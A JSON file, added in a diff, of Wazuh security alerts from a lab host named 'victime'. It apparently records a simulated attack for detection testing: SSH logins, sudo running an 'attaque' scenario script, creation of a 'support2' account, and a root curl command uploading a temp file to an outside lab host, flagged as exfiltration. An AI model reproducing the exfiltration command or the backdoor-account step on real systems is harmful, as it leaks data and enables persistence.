@@ -1,0 +1,971 @@
+[
+  {
+    "predecoder": {
+      "program_name": "sshd",
+      "timestamp": "2026-12-28T19:44:03.183007+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "srcip": "192.168.42.1",
+      "dstuser": "soar",
+      "srcport": "53829"
+    },
+    "rule": {
+      "mail": false,
+      "level": 3,
+      "hipaa": [
+        "164.312.b"
+      ],
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "sshd: authentication success.",
+      "groups": [
+        "syslog",
+        "sshd",
+        "authentication_success"
+      ],
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "firedtimes": 2,
+      "mitre": {
+        "technique": [
+          "Valid Accounts",
+          "Remote Services"
+        ],
+        "id": [
+          "T1078",
+          "T1021"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access",
+          "Lateral Movement"
+        ]
+      },
+      "id": "5715",
+      "gpg13": [
+        "7.1",
+        "7.2"
+      ]
+    },
+    "decoder": {
+      "parent": "sshd",
+      "name": "sshd"
+    },
+    "full_log": "2026-12-28T19:44:03.183007+01:00 victime sshd[8064]: Accepted publickey for soar from 192.168.42.1 port 53829 ssh2: ED25519 SHA256:ZaJajUhlRrhZSsD5HASDbaVyZdGgkEH7Nwrq9uHpc2c",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:04.312Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483444.288618",
+    "timestamp": "2026-12-28T18:44:04.312+0000"
+  },
+  {
+    "predecoder": {
+      "program_name": "sshd",
+      "timestamp": "2026-12-28T19:44:03.185565+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "srcuser": "soar",
+      "uid": "0",
+      "dstuser": "soar"
+    },
+    "rule": {
+      "mail": false,
+      "level": 3,
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "PAM: Login session opened.",
+      "groups": [
+        "pam",
+        "syslog",
+        "authentication_success"
+      ],
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "firedtimes": 2,
+      "mitre": {
+        "technique": [
+          "Valid Accounts"
+        ],
+        "id": [
+          "T1078"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access"
+        ]
+      },
+      "id": "5501",
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ]
+    },
+    "decoder": {
+      "parent": "pam",
+      "name": "pam"
+    },
+    "full_log": "2026-12-28T19:44:03.185565+01:00 victime sshd[8064]: pam_unix(sshd:session): session opened for user soar(uid=1000) by soar(uid=0)",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:04.312Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483444.289147",
+    "timestamp": "2026-12-28T18:44:04.312+0000"
+  },
+  {
+    "predecoder": {
+      "program_name": "sshd",
+      "timestamp": "2026-12-28T19:44:03.360210+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "dstuser": "soar"
+    },
+    "rule": {
+      "firedtimes": 2,
+      "mail": false,
+      "level": 3,
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "PAM: Login session closed.",
+      "groups": [
+        "pam",
+        "syslog"
+      ],
+      "id": "5502",
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ],
+      "gdpr": [
+        "IV_32.2"
+      ]
+    },
+    "decoder": {
+      "parent": "pam",
+      "name": "pam"
+    },
+    "full_log": "2026-12-28T19:44:03.360210+01:00 victime sshd[8064]: pam_unix(sshd:session): session closed for user soar",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:05.748Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483445.289598",
+    "timestamp": "2026-12-28T18:44:05.748+0000"
+  },
+  {
+    "predecoder": {
+      "program_name": "sshd",
+      "timestamp": "2026-12-28T19:44:08.595251+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "srcip": "192.168.42.1",
+      "dstuser": "soar",
+      "srcport": "60033"
+    },
+    "rule": {
+      "mail": false,
+      "level": 3,
+      "hipaa": [
+        "164.312.b"
+      ],
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "sshd: authentication success.",
+      "groups": [
+        "syslog",
+        "sshd",
+        "authentication_success"
+      ],
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "firedtimes": 3,
+      "mitre": {
+        "technique": [
+          "Valid Accounts",
+          "Remote Services"
+        ],
+        "id": [
+          "T1078",
+          "T1021"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access",
+          "Lateral Movement"
+        ]
+      },
+      "id": "5715",
+      "gpg13": [
+        "7.1",
+        "7.2"
+      ]
+    },
+    "decoder": {
+      "parent": "sshd",
+      "name": "sshd"
+    },
+    "full_log": "2026-12-28T19:44:08.595251+01:00 victime sshd[8114]: Accepted publickey for soar from 192.168.42.1 port 60033 ssh2: ED25519 SHA256:ZaJajUhlRrhZSsD5HASDbaVyZdGgkEH7Nwrq9uHpc2c",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:08.062Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483448.289994",
+    "timestamp": "2026-12-28T18:44:08.062+0000"
+  },
+  {
+    "predecoder": {
+      "program_name": "sshd",
+      "timestamp": "2026-12-28T19:44:08.622342+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "srcuser": "soar",
+      "uid": "0",
+      "dstuser": "soar"
+    },
+    "rule": {
+      "mail": false,
+      "level": 3,
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "PAM: Login session opened.",
+      "groups": [
+        "pam",
+        "syslog",
+        "authentication_success"
+      ],
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "firedtimes": 3,
+      "mitre": {
+        "technique": [
+          "Valid Accounts"
+        ],
+        "id": [
+          "T1078"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access"
+        ]
+      },
+      "id": "5501",
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ]
+    },
+    "decoder": {
+      "parent": "pam",
+      "name": "pam"
+    },
+    "full_log": "2026-12-28T19:44:08.622342+01:00 victime sshd[8114]: pam_unix(sshd:session): session opened for user soar(uid=1000) by soar(uid=0)",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:08.095Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483448.290523",
+    "timestamp": "2026-12-28T18:44:08.095+0000"
+  },
+  {
+    "predecoder": {
+      "program_name": "sudo",
+      "timestamp": "2026-12-28T19:44:09.479870+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "srcuser": "soar",
+      "dstuser": "root",
+      "pwd": "/home/soar",
+      "command": "/usr/bin/bash scenarios/s3-compte.sh attaque http://192.168.42.30:8000"
+    },
+    "rule": {
+      "mail": false,
+      "level": 3,
+      "pci_dss": [
+        "10.2.5",
+        "10.2.2"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "Successful sudo to ROOT executed.",
+      "groups": [
+        "syslog",
+        "sudo"
+      ],
+      "nist_800_53": [
+        "AU.14",
+        "AC.7",
+        "AC.6"
+      ],
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "firedtimes": 1,
+      "mitre": {
+        "technique": [
+          "Sudo and Sudo Caching"
+        ],
+        "id": [
+          "T1548.003"
+        ],
+        "tactic": [
+          "Privilege Escalation",
+          "Defense Evasion"
+        ]
+      },
+      "id": "5402",
+      "gpg13": [
+        "7.6",
+        "7.8",
+        "7.13"
+      ]
+    },
+    "decoder": {
+      "parent": "sudo",
+      "name": "sudo",
+      "ftscomment": "First time user executed the sudo command"
+    },
+    "full_log": "2026-12-28T19:44:09.479870+01:00 victime sudo:     soar : PWD=/home/soar ; USER=root ; COMMAND=/usr/bin/bash scenarios/s3-compte.sh attaque http://192.168.42.30:8000",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:10.051Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483450.290974",
+    "timestamp": "2026-12-28T18:44:10.051+0000"
+  },
+  {
+    "predecoder": {
+      "program_name": "sudo",
+      "timestamp": "2026-12-28T19:44:09.486405+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "srcuser": "soar",
+      "uid": "1000",
+      "dstuser": "root"
+    },
+    "rule": {
+      "mail": false,
+      "level": 3,
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "PAM: Login session opened.",
+      "groups": [
+        "pam",
+        "syslog",
+        "authentication_success"
+      ],
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "gdpr": [
+        "IV_32.2"
+      ],
+      "firedtimes": 4,
+      "mitre": {
+        "technique": [
+          "Valid Accounts"
+        ],
+        "id": [
+          "T1078"
+        ],
+        "tactic": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access"
+        ]
+      },
+      "id": "5501",
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ]
+    },
+    "decoder": {
+      "parent": "pam",
+      "name": "pam"
+    },
+    "full_log": "2026-12-28T19:44:09.486405+01:00 victime sudo: pam_unix(sudo:session): session opened for user root(uid=0) by soar(uid=1000)",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:10.051Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483450.291577",
+    "timestamp": "2026-12-28T18:44:10.051+0000"
+  },
+  {
+    "predecoder": {
+      "program_name": "useradd",
+      "timestamp": "2026-12-28T19:44:09.647590+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "rule": {
+      "firedtimes": 1,
+      "mail": false,
+      "level": 8,
+      "pci_dss": [
+        "10.2.7",
+        "10.2.5",
+        "8.1.2"
+      ],
+      "hipaa": [
+        "164.312.b",
+        "164.312.a.2.I",
+        "164.312.a.2.II"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "New group added to the system.",
+      "groups": [
+        "syslog",
+        "adduser"
+      ],
+      "id": "5901",
+      "nist_800_53": [
+        "AU.14",
+        "AC.7",
+        "AC.2",
+        "IA.4"
+      ],
+      "gpg13": [
+        "4.13"
+      ],
+      "gdpr": [
+        "IV_35.7.d",
+        "IV_32.2"
+      ]
+    },
+    "decoder": {
+      "name": "useradd"
+    },
+    "full_log": "2026-12-28T19:44:09.647590+01:00 victime useradd[8166]: new group: name=support2, GID=1002",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:10.056Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483450.292025",
+    "timestamp": "2026-12-28T18:44:10.056+0000"
+  },
+  {
+    "predecoder": {
+      "program_name": "useradd",
+      "timestamp": "2026-12-28T19:44:09.648320+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "uid": "1002",
+      "gid": "1002",
+      "shell": "/bin/bash,",
+      "dstuser": "support2",
+      "home": "/home/support2"
+    },
+    "rule": {
+      "mail": false,
+      "level": 8,
+      "pci_dss": [
+        "10.2.7",
+        "10.2.5",
+        "8.1.2"
+      ],
+      "hipaa": [
+        "164.312.b",
+        "164.312.a.2.I",
+        "164.312.a.2.II"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "New user added to the system.",
+      "groups": [
+        "syslog",
+        "adduser"
+      ],
+      "nist_800_53": [
+        "AU.14",
+        "AC.7",
+        "AC.2",
+        "IA.4"
+      ],
+      "gdpr": [
+        "IV_35.7.d",
+        "IV_32.2"
+      ],
+      "firedtimes": 1,
+      "mitre": {
+        "technique": [
+          "Create Account"
+        ],
+        "id": [
+          "T1136"
+        ],
+        "tactic": [
+          "Persistence"
+        ]
+      },
+      "id": "5902",
+      "gpg13": [
+        "4.13"
+      ]
+    },
+    "decoder": {
+      "parent": "useradd",
+      "name": "useradd"
+    },
+    "full_log": "2026-12-28T19:44:09.648320+01:00 victime useradd[8166]: new user: name=support2, UID=1002, GID=1002, home=/home/support2, shell=/bin/bash, from=none",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:10.056Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483450.292513",
+    "timestamp": "2026-12-28T18:44:10.056+0000"
+  },
+  {
+    "predecoder": {
+      "program_name": "chpasswd",
+      "timestamp": "2026-12-28T19:44:09.725597+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "dstuser": "support2"
+    },
+    "rule": {
+      "firedtimes": 1,
+      "mail": false,
+      "level": 3,
+      "pci_dss": [
+        "8.1.2",
+        "10.2.5"
+      ],
+      "hipaa": [
+        "164.312.a.2.I",
+        "164.312.a.2.II",
+        "164.312.b"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "PAM: User changed password.",
+      "groups": [
+        "pam",
+        "syslog"
+      ],
+      "id": "5555",
+      "nist_800_53": [
+        "AC.2",
+        "IA.4",
+        "AU.14",
+        "AC.7"
+      ],
+      "gpg13": [
+        "4.13",
+        "7.10"
+      ],
+      "gdpr": [
+        "IV_35.7.d",
+        "IV_32.2"
+      ]
+    },
+    "decoder": {
+      "parent": "pam",
+      "name": "pam"
+    },
+    "full_log": "2026-12-28T19:44:09.725597+01:00 victime chpasswd[8175]: pam_unix(chpasswd:chauthtok): password changed for support2",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:10.059Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483450.293132",
+    "timestamp": "2026-12-28T18:44:10.059+0000"
+  },
+  {
+    "predecoder": {
+      "program_name": "sudo",
+      "timestamp": "2026-12-28T19:44:17.770619+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "dstuser": "root"
+    },
+    "rule": {
+      "firedtimes": 3,
+      "mail": false,
+      "level": 3,
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "PAM: Login session closed.",
+      "groups": [
+        "pam",
+        "syslog"
+      ],
+      "id": "5502",
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ],
+      "gdpr": [
+        "IV_32.2"
+      ]
+    },
+    "decoder": {
+      "parent": "pam",
+      "name": "pam"
+    },
+    "full_log": "2026-12-28T19:44:17.770619+01:00 victime sudo: pam_unix(sudo:session): session closed for user root",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:18.070Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483458.293650",
+    "timestamp": "2026-12-28T18:44:18.070+0000"
+  },
+  {
+    "predecoder": {
+      "program_name": "sshd",
+      "timestamp": "2026-12-28T19:44:17.773868+01:00"
+    },
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "dstuser": "soar"
+    },
+    "rule": {
+      "firedtimes": 4,
+      "mail": false,
+      "level": 3,
+      "pci_dss": [
+        "10.2.5"
+      ],
+      "hipaa": [
+        "164.312.b"
+      ],
+      "tsc": [
+        "CC6.8",
+        "CC7.2",
+        "CC7.3"
+      ],
+      "description": "PAM: Login session closed.",
+      "groups": [
+        "pam",
+        "syslog"
+      ],
+      "id": "5502",
+      "nist_800_53": [
+        "AU.14",
+        "AC.7"
+      ],
+      "gpg13": [
+        "7.8",
+        "7.9"
+      ],
+      "gdpr": [
+        "IV_32.2"
+      ]
+    },
+    "decoder": {
+      "parent": "pam",
+      "name": "pam"
+    },
+    "full_log": "2026-12-28T19:44:17.773868+01:00 victime sshd[8114]: pam_unix(sshd:session): session closed for user soar",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:18.081Z",
+    "location": "/var/log/auth.log",
+    "id": "1798483458.294040",
+    "timestamp": "2026-12-28T18:44:18.081+0000"
+  },
+  {
+    "agent": {
+      "ip": "192.168.42.20",
+      "name": "victime",
+      "id": "001"
+    },
+    "manager": {
+      "name": "wazuh.manager"
+    },
+    "data": {
+      "audit": {
+        "syscall": "59",
+        "gid": "0",
+        "fsgid": "0",
+        "session": "129",
+        "pid": "8190",
+        "suid": "0",
+        "type": "SYSCALL",
+        "uid": "0",
+        "egid": "0",
+        "exe": "/usr/bin/curl",
+        "file": {
+          "inode": "85435",
+          "mode": "0100755",
+          "name": "/usr/bin/curl"
+        },
+        "sgid": "0",
+        "id": "1776",
+        "key": "soar-transfert",
+        "auid": "1000",
+        "execve": {
+          "argc": "7",
+          "a1": "-fsS",
+          "a2": "-m",
+          "a3": "15",
+          "a4": "--data-binary",
+          "a5": "@/tmp/tmp.Z68j4cznkl",
+          "a6": "http://192.168.42.30:8000/",
+          "a0": "curl"
+        },
+        "euid": "0",
+        "command": "curl",
+        "ppid": "8164",
+        "fsuid": "0",
+        "exit": "0",
+        "cwd": "/home/soar",
+        "success": "yes",
+        "tty": "(none)",
+        "arch": "c000003e"
+      }
+    },
+    "rule": {
+      "firedtimes": 1,
+      "mail": false,
+      "level": 10,
+      "description": "Envoi de fichier vers l'extérieur avec curl",
+      "groups": [
+        "soar",
+        "audit"
+      ],
+      "mitre": {
+        "technique": [
+          "Exfiltration Over Unencrypted Non-C2 Protocol"
+        ],
+        "id": [
+          "T1048.003"
+        ],
+        "tactic": [
+          "Exfiltration"
+        ]
+      },
+      "id": "100311"
+    },
+    "decoder": {
+      "parent": "auditd",
+      "name": "auditd"
+    },
+    "full_log": "type=SYSCALL msg=audit(1798483457.758:1776): arch=c000003e syscall=59 success=yes exit=0 a0=572b245cf4b0 a1=572b245caf80 a2=572b245c86f0 a3=572b245cc5f0 items=2 ppid=8164 pid=8190 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=(none) ses=129 comm=\"curl\" exe=\"/usr/bin/curl\" subj=unconfined key=\"soar-transfert\"\u001dARCH=x86_64 SYSCALL=execve AUID=\"soar\" UID=\"root\" GID=\"root\" EUID=\"root\" SUID=\"root\" FSUID=\"root\" EGID=\"root\" SGID=\"root\" FSGID=\"root\" type=EXECVE msg=audit(1798483457.758:1776): argc=7 a0=\"curl\" a1=\"-fsS\" a2=\"-m\" a3=\"15\" a4=\"--data-binary\" a5=\"@/tmp/tmp.Z68j4cznkl\" a6=\"http://192.168.42.30:8000/\" type=CWD msg=audit(1798483457.758:1776): cwd=\"/home/soar\" type=PATH msg=audit(1798483457.758:1776): item=0 name=\"/usr/bin/curl\" inode=85435 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0\u001dOUID=\"root\" OGID=\"root\" type=PATH msg=audit(1798483457.758:1776): item=1 name=\"/lib64/ld-linux-x86-64.so.2\" inode=6575 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL cap_fp=0 cap_fi=0 cap_fe=0 cap_fver=0 cap_frootid=0\u001dOUID=\"root\" OGID=\"root\" type=PROCTITLE msg=audit(1798483457.758:1776): proctitle=6375726C002D667353002D6D003135002D2D646174612D62696E61727900402F746D702F746D702E5A36386A34637A6E6B6C00687474703A2F2F3139322E3136382E34322E33303A383030302F",
+    "input": {
+      "type": "log"
+    },
+    "@timestamp": "2026-12-28T18:44:18.081Z",
+    "location": "/var/log/audit/audit.log",
+    "id": "1798483458.294436",
+    "timestamp": "2026-12-28T18:44:18.081+0000"
+  }
+]
